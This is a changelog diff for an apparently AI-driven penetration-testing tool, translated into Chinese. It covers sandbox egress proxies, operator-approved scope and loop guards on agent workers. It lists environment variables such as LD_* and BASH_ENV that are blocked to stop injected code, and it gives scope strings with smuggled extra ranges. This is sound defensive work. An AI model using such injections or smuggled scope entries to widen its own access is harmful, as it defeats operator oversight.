-- **The task egress card no longer truncates silently, collides row keys, or answers with the raw database error (#1066).** The card renders the ten newest proxy decisions of the per-task audit tail, but its "Older entries are not shown." notice was tied only to the backend's `entries_truncated` flag — set above 100 entries or 256 KiB — so between 11 and 100 entries the card's own cap hid rows without saying so. The notice now appears whenever anything is hidden, by the backend flag or by the card's cap. Each row's React key was built from the timestamp, host, port, protocol and byte count, so two identical hits in the same timestamp collided; the row's position is part of the key now. And a failed task-scope read returned its raw error text (Postgres messages included) as `scope_error` to the browser; the server now logs it and the card shows a generic label.
-- **Helm chart follow-ups from the #1006 review: empty port lists, CIDR host bits, the worker CPU limit and init container links.** The admission policy for task NetworkPolicies requires every port list it checks to be non-empty, as it already did for peer lists: an empty list allows every port, and `all()` is true for it (the API server leaves empty lists out of the object today, so the check no longer relies on that). A `sandbox.clusterCIDRs` or `networkPolicy.apiServerCIDRs` entry with bits set beyond its prefix length, such as `10.42.0.5/16`, is refused at render: the backend and the admission policies read it as `10.42.0.0/16`, while the chart's own NetworkPolicies carried it as written, which the API server refuses from Kubernetes 1.36 (`StrictIPCIDRValidation`). `sandbox.worker.cpuLimit` must be at least the worker's 100m request, in whole millicores or in cores with at most three decimals: `0`, `1.5m` and `50m` rendered, and the API server refuses a pod whose request is above its limit. A zero memory limit or volume size is refused too. The panel's init container copies the image's skills with `cp --remove-destination` and changes owners with `chown -h`: the skills emptyDir keeps its content when the pod's init containers run again, and with the image's GNU coreutils `cp -Rp` wrote through a link left there into the file it points to; nothing in the panel creates such a link today. The runner's init container changes the owner of `tasks/` and `egress-audit/` with `chown -h`, so `chown` no longer follows a link swapped in after its check (`mkdir -p` and `chmod` still do). The memory limit is not checked against the worker's 128Mi request. `TestKubeChartRefuses` and `TestKubeChartGuards` cover the four.
+- **范围批准横幅忽略已批准网络 (#1283) 已覆盖的 IP 和 CIDR 行。** 任务上已批准的未扩展 IP/CIDR 授权现在隐藏完全包含在该网络中的待处理 IP/CIDR 行，与目标门和沙箱出口遏制规则相匹配。确切批准的密钥仍然可以清除每种范围类型的继承副本。域行保持完全匹配，因为更广泛的域授予不会选择任务资产读取路径中的子域资产，并且与 Kubernetes 后端的默认拒绝前缀重叠的网络无法关闭并且不覆盖其他横幅行。
+- **范围批准横幅可识别任务已批准的公司出口。** 从已批准的公司授权 (`task_scope_egress`) 冻结的 CIDR 内代理编写的 IP 行不再显示为待处理：`GET /api/tasks/{id}/scope` 现在返回与目标门荣誉 (`db.TaskEgressGrants`) 相同的授权，并且只有当两个沙箱后端都可以强制执行时，横幅才会接受 CIDR 授权。每个已批准任务和公司拨款之外的 IP 仍处于待处理状态，并且不会重写存储的批准行。
+- **在流量捕获开启时，会记录沙箱工作人员命令。** 在 `ARTEX_SANDBOX=required` 模式下，工作人员的 `curl`、`python` 或 `nuclei` 通过任务出口代理，该代理直接中继到目标并且从未到达记录代理，因此工作人员发送的任何内容都不会落在流量中；面板还在 `SSL_CERT_FILE` 和其他 CA 变量中传递了自己的 CA 路径，该路径在工作程序中不存在。打开捕获并在运行器上设置 `ARTEX_CAPTURE_UPSTREAM`（撰写文件设置 `artex:8788` 并将面板附加到新的内部 `capture-net`，任务的代理仅在链接时才加入该内部 capture-net，该任务的代理仅在链接时加入，并且其子网位于每个代理的 never-list 上；面板不加入 `egress-net`），出口代理首先根据任务范围检查每个请求，并像以前一样从不列出并记录它，然后将允许的请求交给记录代理带有 `artex-capture` 标记。标记携带记录代理在启动时生成的捕获令牌，运行程序将其提供给任务代理：在连接的第一个请求时，链仅针对该令牌打开，并且没有它的标记将被拒绝。对于标记的连接，记录代理本身不拨打目标：每个上游连接都通过同一出口代理的直接分支（`:3129`）返回，该分支在相同的策略下检查、固定和拨号并记录 `capture-` 条目，因此重定向或重新绑定名称仍然被拒绝。运行程序将记录 CA（仅作为 CA 证书进行验证）以只读方式安装在 `/etc/artex-capture` 上，并将 CA 变量指向此处。关闭捕获或 `ARTEX_CAPTURE_UPSTREAM` 为空时，不会发生任何变化。不记录 SOCKS5 流量，包括 `nmap` 包装器； Kubernetes 后端没有变化。
+**在必需沙箱模式下，WebFetch 和 http 工具会到达录制代理。** 在流量捕获开启且设置 `ARTEX_SANDBOX=required` 时，WebFetch 以及设置了 `use_recording_proxy` 的 http 工具会通过 `127.0.0.1:8788` 上的录制代理，但沙箱拨号器将该代理当作目标进行检查，因此除非把环回地址加入任务范围，否则每次调用都会失败并提示 `egress denied: IP 127.0.0.1 is not in task scope CIDRs`。面板现在会在启动时注册录制代理的地址；当录制代理是某次调用的代理时，沙箱拨号器会将确切的 `host:port` 作为代理跃点打开。它会固定每个此类连接，因此录制代理将上游连接发送到面板的环回分支，由面板的任务出口策略解析、检查并拨号目标（设置了全局出口代理时通过该代理）：在 URL 检查之后重新绑定到环回或元数据地址的名称会被拒绝。其他行为不变：在请求代理之前，仍会根据任务出口策略检查目标 URL 和每个重定向跃点；另一个环回地址或端口、使用代理名称而非地址、工具自身的代理以及全局代理仍会作为目标接受检查，重定向到录制代理本身也会被拒绝。共享浏览器不受影响：Chromium 自行拨号其代理，面板会检查每次导航 URL。
+- **批准代理请求的主机会通过一次授权清除未批准范围横幅（#1139、#1203）。** `ip` 范围行将其地址存储为主机网络（`a.b.c.d/32`、`v6/128`），并且横幅会发回该值； `POST /api/tasks/{id}/scope` 将任何带有掩码的值归档为 `kind=cidr`，因此批准创建了已批准的 `cidr` 孪生，并将 `ip` 行保留为待处理状态。主机前缀（仅限 IPv4 `/32` 或 IPv6 `/128`）现在被批准为裸 `ip`，无论存储它的类型如何，因此自己任务代理的 `ip` 行会被提升（继承的行会在查看任务上获得授权），同一主机的 `ip` 和 `cidr` 行会折叠为一个待处理条目，并且**批准全部**会为每个主机创建一个授权主机而不是两个。横幅和概述表单在写入之前都会重新读取任务范围：概述添加使用相同的规范形式，并重用等效的已批准的、未展开的自己任务主机行（包括 `cidr` `/32` 孪生），并且横幅会跳过另一个编写器已批准的主机（如果读取失败则中止批准，而不是从过时的快照写入，并在没有任何选定内容仍待处理时进行报告），因此批准会更新一个授权而不是创建第二个授权一；未从过时的快照中重用待处理或扩展的行；等效的前缀拼写（例如 `/032` 和 `/0128`）以及等效的 IPv6 地址拼写（例如 `2001:0db8::1` 和 `2001:db8::1`）被视为同一主机。 IPv4 映射的 IPv6 主机 (`::ffff:0:0/96`) 保留其 `cidr` `/128` 拼写，因为服务器将裸地址重建为无效的 `/32`，而 PostgreSQL 会拒绝这种情况。已存储为 `cidr` 孪生的批准会在冷加载时隐藏横幅中待处理的 `ip` 行，而不将其从存储中清除，因此如果删除已批准的孪生，它可以重新出现。存储的行不会被迁移；更广泛的网络、IPv6 `/32` 网络、另一台主机或另一项任务的授权仍处于待决状态，并且格式错误的主机前缀将保持不变，以供服务器拒绝。
+- 现在，规划器在每一轮中都会看到沙箱出口代理拒绝的主机，标记为现已批准，没有 DNS 地址或未批准，因此在其范围获得批准之前拒绝的主机会重试，而不是报告为无法访问； planner 和 network_access 工具还指出沙箱中 DNS 工具中的 SERVFAIL 不是丢失的记录。不显示不是主机名的拒绝目的地（工作人员选择向代理询问的内容），并且当给定任务代理的范围涵盖主机（已批准的范围行和启用的允许规则）时，主机现在被标记为已批准，而绝不会针对代理的从不列表上的地址。
+- 沙箱出口代理不再将未解析的范围内主机报告为范围拒绝：它使用 TARGET_RESOLVE_FAILED 应答 502（SOCKS 主机无法访问）并记录新决策resolve_failed，并且无法访问的上游是 502 而不是 403。
+- **批准不存在的目标名称将关闭请求，而不是保留调用 (#1196)。** 按名称请求的目标在获得批准后将被解析；当解析器回答该名称不存在时（对于 A 和 AAAA，每个都单独询问，因此空答案旁边的 SERVFAIL 不会被视为缺少名称），例如面板看不到的仅容器名称，批准会被拒绝，返回 422 并且请求保持待决状态，因此等待调用保持阻塞状态，直到有人拒绝为止，并且任何批准都无法完成它。现在，该请求因系统拒绝而被关闭，原因是查找错误（API 回答 409），没有任何固定，并且成绩单的批准卡会重新加载以显示决定。在 Turbo 任务中，调用以 `TARGET_RESOLVE_FAILED` 结束，当 Turbo 在等待期间打开时也是如此。稍后再次呼叫该名字时会再次询问。任何其他查找失败（例如超时）仍然会拒绝批准 422，并让请求再次批准。
+- **Nmap TCP 连接沙箱任务中的扫描通过任务代理 (#1060) 到达批准的目标。** 工作线程没有默认路由，并且库存 nmap 忽略 `ALL_PROXY`，因此 `nmap -sT` 将批准目标的开放端口报告为 `filtered (net-unreach)`。现在，工作程序映像将 TCP 连接扫描作为 `nmap` (`cmd/artex-nmap`) 放在 PATH 上，该扫描通过任务的 SOCKS5 代理进行每个连接，因此代理的范围、never-list 和审核日志仍然决定每个连接。仅当代理建立连接时，才会报告端口 `open`；任何其他端口以及没有可用代理的扫描都会被报告为不确定，从未关闭或过滤。拒绝原始 SYN、UDP 和 ICMP 模式，不支持 `-sV` 和 `-sC`，并且运行上限为 1024 个连接和 5 分钟。重建worker镜像来获取它。
+- **重复相同的 MCP 和 ExecuteExtraTool 读取会触发轮询循环。** 轮询循环防护仅签名 Bash 和 WebFetch，以及所有其他工具（包括 `ExecuteExtraTool`，这是每个 MCP 和延迟工具的运行方式）重置连续记录。工作人员可以导航到相同的 URL，计算相同的表达式，或者对同一页面进行快照，在调用之间使用 `sleep` 来实现整个意图。这些调用现在像读取一样进行签名：内部工具名称加上其参数的规范 JSON 指纹，因此密钥顺序和包装器信封不会隐藏重复。直接 `mcp__…` 调用的签名方式相同。默认情况下，即使对于浏览器读取，响应也必须匹配。自动分类会忽略 MCP 服务器名称。 `ARTEX_ANTIPOLL_READ_TOOLS`、`ARTEX_ANTIPOLL_WAIT_TOOLS` 和 `ARTEX_ANTIPOLL_MUTATE_TOOLS` 按完整工具名称覆盖该分类。写入（单击、键入、填充、提交或 HTTP POST/PUT/PATCH/DELETE）会中断连续记录，而 `SearchExtraTools` 和 `record_fact` 等平台工具仍会将其重置。失败循环会计算相同的规范身份，因此三个相同的 MCP 错误会暂停内部工具名称下的意图。 `ARTEX_ANTIPOLL_REPEAT` 和 `ARTEX_FAILLOOP_REPEAT` 覆盖阈值 3（2–100；未设置或无效保留 3）。 `ARTEX_ANTIPOLL_EXTRA_RESPONSE_HASH=0` 显式禁用额外工具的响应匹配。 `ARTEX_ANTIPOLL_EXTRA_TOOLS` 为既不是 `ExecuteExtraTool` 也不是 `mcp__…` 的工具添加确切名称或 `prefix*` 条目。 Bash 和 WebFetch 签名未更改。
+- **Docker 下载重试暂时性失败。** Dockerfile 的校验和验证的侦察工具版本下载和 Node 现在对任何错误最多重试五次，因此短暂的网络或 DNS 打嗝不再使整个映像构建失败。校验和验证不变。
+- **在沙箱模式下向代理显示容器工作目录。** 在 `ARTEX_SANDBOX=required` 模式下，提示符在 `/app/data/tasks` 下命名面板主机路径，因此使用绝对路径的脚本写入只读 `/app` 并丢失其捕获的响应。提示现在命名工作路径 (`/workspace/...`) 并告诉代理使用 shell 和文件工具的相对路径。
+- **查找重新测试在所需模式下获得独立沙箱**（与 #805 相关）：第一个重新测试回合使用自己的工作程序和工作区，由 Bash 和文件工具共享，并且仅继承源任务的操作员批准的出口范围。完成、失败和取消会删除工作人员、代理和网络，同时保留证据文件。关闭等待对话清理。独立聊天和密封重新测试的后续讨论仍然没有执行上下文。
+- **Kubernetes 任务的 IPv6 范围不再通过 NAT64 到达被拒绝的 IPv4 范围。** NAT64 网关将 `64:ff9b::a.b.c.d` 连接到 `a.b.c.d`，因此覆盖 `64:ff9b::/96` 的范围可以到达环回、私有范围和集群自己的范围；永远无法到达的列表仅包含链接本地的 NAT64 形式。现在，它包含代理 Pod 在没有范围的情况下无法到达的每个 IPv4 范围的 NAT64 形式（私有、环回、链路本地、元数据、多播和保留范围、`ARTEX_KUBE_PROXY_DENIED_CIDRS`、集群 CIDR 和 API 服务器），源自该列表：`64:ff9b::7f00:0/104` 代表 `127.0.0.0/8`。 NetworkPolicy 将它们从包含它们的每个 IPv6 范围块中排除，并在其中删除一个块，然后代理拒绝它们。
+- **具有包含 `::ffff:0:0/96`（例如 `::/0`、`::/1` 或 `::/8`）的 IPv6 范围的 Kubernetes 任务可以运行。**代理 NetworkPolicy 将 IPv4 映射范围 `::ffff:0:0/96` 列为该块的例外，并且 API 服务器拒绝它，因此该任务的每次执行都会失败。不再添加映射范围；映射的地址将 Pod 保留为 IPv4，其中 IPv4 规则适用，并且代理将它们检查为 IPv4。
+- **目标分解器缓存其系统提示**：`DecomposeGoalsWithProvider` 在没有 `DynamicBoundary` 的情况下构建其会话，Norma 将 0 读取为“无缓存断点”，因此目标分解的每一轮都会重新发送其在 Anthropic 配置文件上未缓存的工具和系统提示。现在它设置为 1，相同的断点 #836 给了其他没有全局 MCP 工具的代理。
+- **Exec 请求无法再设置工作线程的代理、`PATH` 或解释器启动变量，或走私范围条目。** 运行程序接受 exec 请求中的任何非秘密环境名称。现在，它拒绝 400 个代理变量（任何情况）、`PATH`、`LD_*` 以及使 shell 或解释器运行额外代码的变量（`BASH_ENV`、`ENV`、`SHELLOPTS`、`PS4`、`NODE_OPTIONS`、`PERL5OPT`、`PYTHONSTARTUP` 等）；面板将它们从它转发的环境中删除。范围条目会被一一检查并以规范形式传递：不是有效域、前缀或地址或具有区域的 IPv6 地址的条目将被删除并随任务一起记录，永远不会以逗号分隔，因此 `1.2.3.4/32,10.0.0.0/8` 或 `fe80::1%x,0.0.0.0/0` 无法再添加无人批准的范围。范围列表的上限为 8,192 个条目，每个条目大小为 120 KiB。
+- **Docker 更新再次重用运行时映像层**：运行时阶段在第一个 `RUN` 之前声明了 `ARTEX_VERSION` 和 `ARTEX_REVISION`，并且声明的构建参数是后面每个 `RUN` 的缓存键的一部分。 `update.sh` 将新提交写入 `.env`，因此每次更新都会重新安装 apt 软件包、bbot、Playwright 和阶段的其余部分（每次更新 6 到 11 分钟），并在构建缓存中留下约 8 GB 层的另一个副本。参数和使用它们的 `LABEL` 现在出现在阶段的末尾。 Go、Next.js 和 npm 缓存也会在构建之间作为 BuildKit 缓存挂载保留，因此代码更改只会重新编译更改的内容：更新重建会缩短到不到一分钟。
+- **退出 124 的命令不再删除 Docker 工作线程。** 运行程序将每个退出代码 124 视为其自己的超时，并删除了任务的工作线程容器，这也停止了任务的后台作业。 `timeout 5 curl ...` 等命令本身会退出 124。现在，仅当命令运行至少 `timeout_ms` 时，退出 124 才算作运行程序超时。
+- **`exact_ip` 任务允许规则授予沙箱出口**：出口允许列表读取任务允许 `ip` 类型的规则，但规则表从不存储此类规则，因此 `exact_ip` 允许规则不授予任何内容。作用范围为一个私有地址 (`10.0.0.5`) 的任务无法从沙箱直接或通过仅解析到该地址的名称来访问该地址。 `exact_ip` 允许规则现在将允许的 CIDR 作为主机前缀加入，就像 `cidr` 允许规则一样。
+- **资产拦截规则拒绝格式错误的域模式。** `exact_domain` 和 `domain_suffix` 模式（全局规则、任务规则、任务创建和任务模板）现在在包含空格或控制字符、空标签（`a..example.com`、前导点或多个尾随点：`example.com..` 过去存储为 `example.com.`，一种原始消费者不匹配的表单）时回答 400，单个标签（`com`，也拒绝 `domain_suffix`，因此 TLD 范围的规则超出范围）、URL 或通配符（`*`、`/`、`:`；`exact_domain` 采用 `https://example.com` 或 `*.example.com` 并且从未匹配）、IP 文字或全数字最后一个标签（`192.0.2.1`、`127.1`；使用 `exact_ip` 或 `cidr`），或 IDNA 配置文件拒绝的非 ASCII 或 `xn--` 标签 (`_bücher.example`)，其没有单一规范拼写。 `fuzzy_domain` 模式拒绝空格、控制字符和双点（包括规范化后的表意字符和全角点），并保留前导点和尾随点以及单个标签 (`.gov.cn`)。有效域的存储方式与以前完全相同，并且匹配器仍然宽松地规范化目标。不迁移现有行。拦截层现在使用 `idna.Lookup` 作为目标名称，即规则使用的配置文件；以前的配置文件具有相同的选项，因此目标规范化不会改变，并且其评论错误地表示它接受下划线标签：两个配置文件都拒绝它们，并且这样的名称与所写的相比是小写的。
+- **关闭任务的目标门会释放其等待批准**：等待者观察其 2 秒轮询上的实时标志，关闭打开的请求，以便稍后的单击不再固定目标，并让普通的目标门控调用继续，就像在非门控任务上一样；规则或法官批准已合并到请求中的呼叫将被告知重试，因为未获得批准。切换后（关闭前或在其他实例上）点击的批准在任务行锁下被拒绝，并记录为系统拒绝而无批准者；决策 API 回答 409 (#804)。
+- **`GET /api/tasks/{id}/scope` 报告范围批准**：其后面的查询未选择 `approved_by_operator` 或 `expanded`，因此每一行都返回 `approved_by_operator: false` 和 `expanded: false`，包括授予沙箱出口的操作员批准的行。现在，行包含存储的两列，分别用于任务自身的范围和其源任务的范围。
+- **OpenAI 响应格式不再默认为 `gpt-5`**：OpenAI 在 2026 年 12 月 11 日关闭 `gpt-5` 并将 `gpt-6.2-sol` 列为其替代品，因此没有 `ARTEX_LLM_MODEL` 的 `ARTEX_LLM_PROVIDER=openai-responses`（或通过没有模型的 API 保存的配置文件）将开始失败。现在默认值为 `gpt-6.2-sol`；配置文件或 `ARTEX_LLM_MODEL` 中设置的模型保持原样。使用 `ARTEX_LLM_BASE_URL` 设置但不服务 `gpt-6.2-sol` 的网关需要显式设置 `ARTEX_LLM_MODEL`。
+- **`start.sh` 在崩溃退避期间停止**：在重新启动之前主管睡眠时到达的 SIGTERM 或 SIGINT 仅在睡眠后处理，然后循环再次启动 `artex` 并等待它，因此 `docker stop` 等待其宽限期结束并 SIGKILL 一个新启动的服务器。现在可以中断退避睡眠，并且循环在每次启动之前检查挂起的停止。 `scripts/test-start-sh.sh` 在 CI 中涵盖了它。
+- **暂停的任务不再超时**：截止时间协调器在任务暂停时继续计数，因此暂停超过其截止时间（或重新启动后恢复暂停）的任务运行最后一轮计划器，并在恢复之前设置为 `timeout`，并且在恢复后，引擎仍然使用暂停之前缓存的截止时间。现在，协调器在任务暂停时等待，并恢复刷新缓存的截止时间，并记回暂停的时间间隔 (#1)。
+- **每个任务启动都会写入一次空沙箱出口警告。** 在 `ARTEX_SANDBOX=required` 模式下，在 #833 中为范围行不允许出口的任务添加的警告会在每次 `Engine.Run` 调用上再次附加，作为活动和日志行。引擎在已经运行的任务上再次调用 `Run`（恢复、意图重新运行、查找后续任务、目标分解、活动任务端点），因此活动提要充满了副本。现在，检查仅在任务真正开始时运行。
+- **聊天机器人命令在换行符或制表符后接受其参数。** `parseCommand` 仅在空格处将命令与其参数分开，因此 `/task` 后跟换行符，`42` 得到“未知命令”，`/task@bot` 后跟换行符，`42` 被视为发送给另一个机器人并被忽略。现在它在第一个空白字符处分割。
+- **小于 1 MB 或 1 GB 的文件大小不再显示为“1024.0 KB”或“1024.0 MB”。** `formatBytes` 仅从 1024 移至下一个单位，一位十进制值从 1023.95 向上舍入为“1024.0”，因此 1,048,575 字节显示为“1024.0 KB”。现在它从 1023.95 移动到下一个单位，就像 `formatTokens` 对于“1000k”所做的那样。
+- **重定向任务仅重写旧主机，而不是包含它的主机。** `RetargetTask` 替换了目标中旧主机的每个不区分大小写的出现，开放目标节点和约束，因此重定向 `10.0.0.1` 也将 `10.0.0.10` 变成 `10.0.0.50`，并且 `example.com` 重写了 `notexample.com` 和 `example.com.evil.net`。现在，仅当匹配项不属于较长主机名或地址时才会被替换； `api.example.com` 等子域仍遵循新主机。 `[Target: ...]` 后缀也是在整个主机上决定的，因此当新目标是 `10.0.0.1` 时，命名为 `10.0.0.10` 的目标就会得到它。
+- **签出构建指令现在构建每个任务的沙箱映像。** `artex-worker` 和 `artex-egress-proxy` 是 `docker-compose.yml` 中的仅构建服务 - 运行程序从 Docker 套接字实例化每个任务的一个容器 - 普通的 `docker compose up -d --build` 两者都不会选择，因此在 README 快速启动、README 和 INSTALL.md 选项之后进行安装2、Docker 桌面注释、`docs/OPS.md` 或手动更新指令启动了一个看起来健康的堆栈，其第一个任务因 `No such image: artex-egress-proxy:local` 失败并因沙箱不可用而暂停（#900；也是 #981 背后的全新安装重现）。 `install.sh` 和 `update.sh` 已经构建了三个图像；现在，每个记录的手动路径在 `docker compose up -d` 之前都显示相同的两个构建命令（`docker compose build artex artex-runner`，然后是 `docker compose --profile build-only build artex-worker artex-egress-proxy`），README 对 `./update.sh` 的描述与脚本运行的内容匹配，并且 `docs/install-video-script.md` 记录更正的命令。
+- **重复一个确定性失败的工具调用的工作人员会暂停操作员输入的意图 (#894)。** 轮询循环和恒定响应防护仅在成功结果时触发，因此使用相同输入不断调用同一工具并收到相同错误的工作人员（例如，覆盖工具在无目标意图上回答 `record_coverage requires a task context`）可以每轮重试，直到运行达到其轮次上限，从而无进展地销毁代币。故障循环防护现在监视工作程序在共享捕获路径中运行：它对每个（工具、输入、错误）签名的错误结果进行计数，规范化输入 JSON，以便格式化差异是相同的调用，并在比较输出之前剥离每个调用的 `UNTRUSTED_OUTPUT` 随机数；一旦意图的预算用完，用于替换被拒绝的工具调用的预算总结拒绝不算在内，因此用尽的意图通常会解决，而不是因自己的拒绝而暂停。第三次相同的失败后，使用 `ErrFailLoopDetected` 取消运行，引擎将意图设置为暂停，并发布命名该工具的 `OPERATOR INPUT REQUESTED` 活动，以便操作员可以回复指导，意图从其记录中恢复。同一调用稍后成功会清除其失败计数，因此间歇性失败不会累积为暂停。
+- **任务出口卡不再静默截断、冲突行键或回答原始数据库错误 (#1066)。** 该卡呈现每个任务审计尾部的十个最新代理决策，但其“不显示较旧的条目”。通知仅与后端的 `entries_truncated` 标志相关 - 设置为 100 个条目以上或 256 KiB - 因此在 11 到 100 个条目之间，卡自己的上限隐藏了行，而无需说明。现在，只要后端标志或卡的上限隐藏了任何内容，就会出现通知。每行的 React key 都是根据时间戳、主机、端口、协议和字节数构建的，因此同一时间戳中的两个相同的命中会发生冲突；该行的位置现在是键的一部分。失败的任务范围读取将其原始错误文本（包括 Postgres 消息）作为 `scope_error` 返回给浏览器；服务器现在记录它并且卡显示通用标签。
+- **来自 #1006 审查的 Helm 图表后续内容：空端口列表、CIDR 主机位、工作线程 CPU 限制和初始化容器链接。** 任务 NetworkPolicies 的准入策略要求它检查的每个端口列表都是非空的，就像对对等列表所做的那样：空列表允许每个端口，并且 `all()` 对它来说是正确的（API 服务器将空列表排除在外）今天的对象，所以检查不再依赖于它）。位设置超出其前缀长度的 `sandbox.clusterCIDRs` 或 `networkPolicy.apiServerCIDRs` 条目（例如 `10.42.0.5/16`）在渲染时被拒绝：后端和准入策略将其读取为 `10.42.0.0/16`，而图表自己的 NetworkPolicies 按写入方式携带它，API 服务器拒绝 Kubernetes 1.36 (`StrictIPCIDRValidation`)。 `sandbox.worker.cpuLimit` 必须至少是工作线程的 100m 请求，以整个毫核或最多三位小数的核心为单位：渲染的 `0`、`1.5m` 和 `50m`，并且 API 服务器拒绝请求超出其限制的 pod。零内存限制或卷大小也被拒绝。面板的 init 容器使用 `cp --remove-destination` 复制图像的技能，并使用 `chown -h` 更改所有者：当 pod 的 init 容器再次运行时，技能emptyDir 保留其内容，并且图像的 GNU coreutils `cp -Rp` 通过左侧的链接写入它指向的文件中；今天，面板中没有任何内容可以创建这样的链接。运行程序的 init 容器将 `tasks/` 和 `egress-audit/` 的所有者更改为 `chown -h`，因此 `chown` 不再遵循检查后交换的链接（`mkdir -p` 和 `chmod` 仍然如此）。不会根据工作线程的 128Mi 请求检查内存限制。 `TestKubeChartRefuses` 和 `TestKubeChartGuards` 涵盖了四个。
 
-### Removed
+### 已删除
 
-- **The experimental `php2shell` research skill is removed.** It was export-ignored and never part of the release archives, and its vendored exploit PoCs were not shipped in the Docker image, so the skill was not usable there. The three PoC files are exploit code: they triggered Windows Defender and repeated reports that the repository is a trojan on every checkout, while the skill's analysis stays in the git history and the upstream PoC remains available at `ikow/php2shell-poc` for a lab.
+- **实验性的 `php2shell` 研究技能已被删除。** 它被导出忽略，并且从未成为发布档案的一部分，并且其供应商的漏洞利用 PoC 未在 Docker 映像中提供，因此该技能在那里不可用。这三个 PoC 文件是漏洞利用代码：它们触发 Windows Defender 并在每次检出时重复报告该存储库是木马，而技能的分析保留在 git 历史记录中，并且上游 PoC 仍然可以在 `ikow/php2shell-poc` 上供实验室使用。
 
-### Dependencies
+### 依赖关系
 
-- **Runtime and dependency updates.** Bumped `BaaRai/Norma` to `v0.4.14` (#1457), `projectdiscovery/dnsx` to `v1.3.1` (#1176), `mvdan.cc/sh/v3` to `v3.15.0` (#1179), `modernc.org/sqlite` to `v1.64.0` (#1178), `go-mitmproxy` to `v1.9.5` (#1159), `golang.org/x/net` to `v0.64.0` (#1257), Go toolchain to `1.26.12` (#1430), AWS SDK v2 (`transfermanager`, #1267), `puppeteer-core` 26 (#1207), `bbot` 3.1.0 (#1208), and GitHub Actions.
+- **运行时和依赖项更新。** 将 `BaaRai/Norma` 更改为 `v0.4.14` (#1457)、`projectdiscovery/dnsx` 更改为 `v1.3.1` (#1176)、`mvdan.cc/sh/v3` 更改为 `v3.15.0` (#1179)、`modernc.org/sqlite` 更改为 `v1.64.0` (#1178)、 `go-mitmproxy` 到 `v1.9.5` (#1159)、`golang.org/x/net` 到 `v0.64.0` (#1257)、转到工具链到 `1.26.12` (#1430)、AWS SDK v2 (`transfermanager`、#1267)、 `puppeteer-core` 26 (#1207)、`bbot` 3.1.0 (#1208) 和 GitHub 操作。
 
-### Contributors
+### 贡献者
 
-Thanks to @00xcyd, @AdrianSantamariaR, @Aether-0, @AetherAi4, @Alavi1412, @aloneangel45, @Amirhosseing, @amshivang, @askmorse, @Beehtrix, @BrianCMaloney, @c4nc, @ccuuy, @ch4xer, @chaitanya0305, @chronoloq, @Coff0xc, @divya0795, @Dukotah, @ege-arhan, @eljouan, @extimsu, @Farhan-25, @fiestorra, @firebitsbr, @Firpo7, @GabrielMorais99, @garrettsutula, @GeneralTony007, @ghozzza, @Givemeboga, @goul4rt, @guofeng201507, @hakarrr, @HalxDocs, @Haniubub, @Henglie, @Hop89, @IamLugus, @IhateStomachProblems, @jamesKhor, @jedrzejsieracki, @johnnsonxx, @kalt2212, @Karamazov06, @kernelstub, @kezyandrew, @kobadaidesu, @leninworld, @LoniKarmon, @lukavtz, @lulzkiller666, @MajestyChibuikem, @MEsfits, @MirzaHasnat, @NeuraMax, @NeuronAddict, @nh4ttruong, @nirlep1204, @njagan04, @oliemansm, @P0LESTAR, @P4wnda, @patsevanton, @pld, @poliakarmai, @rajpreetcodes, @renaesop, @rsteach, @rtfernandes, @rudycelekli, @sajdakabir, @sarankumar1325, @simonhaskelly, @Sinfinal, @sisantaChhatoi, @skjoldar, @sresarehumantoo, @stella-h-choi, @superhelten, @thecorporatetractor, @tonamson, @UknownPerson, @Varshith-Kali, @Vasco0x4, @WinePaster, @wl102, @Xana3x, @Xeonacid, @Xyra77, @xz-dev, @ykzird, @YunzhouLi-hub for the code in this release.
+感谢@00xcyd、@AdrianSantamariaR、@Aether-0、@AetherAi4、@Alavi1412、@aloneangel45、@Amirhosseing、@amshivang、@askmorse、@Beehtrix、@BrianCMaloney、@c4nc、@ccuuy、@ch4xer、@chaitanya0305、@chronoloq、@Coff0xc、 @divya0795、@Dukotah、@ege-arhan、@eljouan、@extimsu、@Farhan-25、@fiestorra、@firebitsbr、@Firpo7、@GabrielMorais99、@garrettsutula、@GeneralTony007、@ghozzza、@Givemeboga、@goul4rt、@guofeng201507、@hakarrr、 @HalxDocs、@Haniubub、@Henglie、@Hop89、@IamLugus、@IhateStomachProblems、@jamesKhor、@jedrzejsieracki、@johnnsonxx、@kalt2212、@Karamazov06、@kernelstub、@kezyandrew、@kobadaidesu、@leninworld、@LoniKarmon、@lukavtz、 @lulzkiller666、@MajestyChibuikem、@MEsfits、@MirzaHasnat、@NeuraMax、@NeuronAddict、@nh4ttruong、@nirlep1204、@njagan04、@oliemansm、@P0LESTAR、@P4wnda、@patsevanton、@pld、@poliakarmai、@rajpreetcodes、 @renaesop、@rsteach、@rtfernandes、@rudycelekli、@sajdakabir、@sarankumar1325、@simonhaskelly、@Sinfinal、@sisantaChhatoi、@skjoldar、@sresare humantoo、@stella-h-choi、@superhelten、@thecorporatetractor、@tonamson、@UknownPerson、@Varshith-Kali、 @Vasco0x4、@WinePaster、@wl102、@Xana3x、@Xeonacid、@Xyra77、@xz-dev、@ykzird、@YunzhouLi-hub 用于此版本中的代码。
 
 ## [0.7.1] - 2026-12-01
 
-### Security
+### 安全性
 
-- **Per-task execution sandbox is the default.** `Bash`, custom command and script tools run in a disposable `artex-worker` container created by `artex-runner`, never in the panel container. Stdio MCP servers are not started on the panel in required mode; HTTP and SSE MCP clients keep their existing checks. The worker has uid/gid 10001, a read-only rootfs, `cap-drop ALL`, no key or database mount, only its task workspace, and only an internal task network. A per-task `artex-egress-proxy` enforces a deny-by-default domain and CIDR allowlist with DNS pinning, HTTP/HTTPS CONNECT and SOCKS5, blocks IMDS, RFC1918, loopback, link-local and IPv6 unless explicitly approved, and writes its audit log outside the worker workspace. The runner and the three images are part of `docker-compose.yml`, `docker-compose.ghcr.yml`, `install.sh` and `update.sh`; the release publishes the runner, worker and egress-proxy images beside the panel. `ARTEX_SANDBOX=off` is the explicit, loud degraded mode.
-- **The sandbox egress allowlist is operator-owned, not agent-writable.** Migration `0023_task_scope_operator_approval.sql` adds `task_scope.approved_by_operator`. Only operator-approved rows (Task Scope UI, operator-selected companies, operator retarget) grant egress; `add_task_scope`, `insert_assets`, agent-spawned company scope and expanded rows are coverage-only. `WebFetch` and the shared browser use the same policy. Existing `source='manual'` rows are backfilled; goal-derived (`source='agent'`) and auto (`source='auto'`) scopes must be re-approved once in Task Scope. Target-gate approval clears only the tool-call gate, and the denial message says so.
-- **Startup is fail-closed and key permissions are enforced.** The isolation self-test stops the server on every platform unless `ARTEX_ALLOW_UNISOLATED=1` is explicitly set. The key directory is tightened to 0700 and existing key files to 0600 at startup, so a host bind mount cannot mask the image permissions.
